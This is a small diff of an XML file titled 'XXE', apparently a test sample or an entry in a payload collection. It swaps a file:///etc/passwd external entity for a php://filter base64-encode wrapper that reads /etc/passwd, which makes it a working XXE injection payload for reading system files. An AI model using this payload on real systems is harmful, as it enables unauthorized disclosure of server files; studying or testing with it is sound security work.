@@ -1,6 +1,6 @@
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE test [
-  <!ENTITY data SYSTEM "file:///etc/passwd">
+  <!ENTITY data SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
 ]>
 <test>
   <title>XXE</title>
